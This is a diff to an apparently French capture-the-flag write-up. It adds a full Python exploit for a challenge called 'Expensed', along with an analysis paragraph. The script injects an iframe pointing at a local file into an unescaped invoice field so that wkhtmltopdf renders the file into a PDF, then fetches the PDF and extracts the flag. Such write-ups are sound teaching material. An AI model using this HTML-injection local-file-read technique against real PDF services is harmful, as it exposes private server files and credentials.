@@ -51,6 +51,63 @@ wkhtmltopdf charge `file:///flag.txt` et rend son contenu à l'intérieur du PDF
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com /flag.txt
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Expensed" (Hack The Holiday's 2026, MEDIUM, 250 pts)
+-----------------------------------------------------------------------------
+Facturation freelance -> telechargement d'une facture en PDF. L'apercu HTML
+echappe les champs, mais le gabarit PDF (/invoice.pdf) les insere en HTML BRUT.
+Le PDF est genere par wkhtmltopdf avec l'ACCES AUX FICHIERS LOCAUX ACTIVE.
+=> on injecte <iframe src="file:///flag.txt"> dans un champ (bill_to) ; le
+moteur rend le contenu du fichier local DANS le PDF -> on lit le flag.
+
+Usage : python exploit.py https://<instance>...  [chemin_flag]
+"""
+import sys, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+FLAG_PATH = sys.argv[2] if len(sys.argv) > 2 else "/flag.txt"
+S = requests.Session()
+
+def main():
+    payload = ('<iframe src="file://' + FLAG_PATH + '" '
+               'width="600" height="120"></iframe>')
+    data = {
+        "number": "INV-2026-001",
+        "client": "Acme Corp",
+        "bill_to": payload,          # champ injecte (non echappe dans le gabarit PDF)
+        "desc[]": "Consulting",
+        "qty[]": "1",
+        "rate[]": "100",
+        "notes": "merci",
+    }
+    r = S.post(BASE + "/build", data=data, allow_redirects=True, timeout=20)
+    print("[*] /build :", r.status_code)
+
+    # Le PDF est mis en cache : on casse le cache avec un parametre de version.
+    pdf = S.get(BASE + "/invoice.pdf?v=2", timeout=30)
+    out = "invoice_flag.pdf"
+    open(out, "wb").write(pdf.content)
+    print("[*] PDF enregistre :", out, "(", len(pdf.content), "octets )")
+
+    # Le flag est rendu visuellement dans le PDF (iframe file://). Extraction texte :
+    try:
+        import pypdf
+        txt = "".join(p.extract_text() or "" for p in pypdf.PdfReader(out).pages)
+        import re
+        m = re.search(r"WEBVERSE\{[^}]+\}", txt)
+        print("\n[+] FLAG :", m.group(0) if m else "voir " + out + " (iframe file://)")
+    except Exception:
+        print("[*] Ouvre", out, "pour lire le flag rendu par l'iframe file://")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** On crée une facture via `/build`. L'aperçu HTML échappe correctement les champs, mais le gabarit du PDF insère le champ `bill_to` en HTML brut. Comme le PDF est produit par wkhtmltopdf avec l'accès aux fichiers locaux activé, on injecte `<iframe src="file:///flag.txt">` dans `bill_to` : lors de la génération, le moteur lit le fichier local et en rend le contenu dans le PDF. On télécharge `/invoice.pdf` (en cassant le cache) et le flag apparaît.
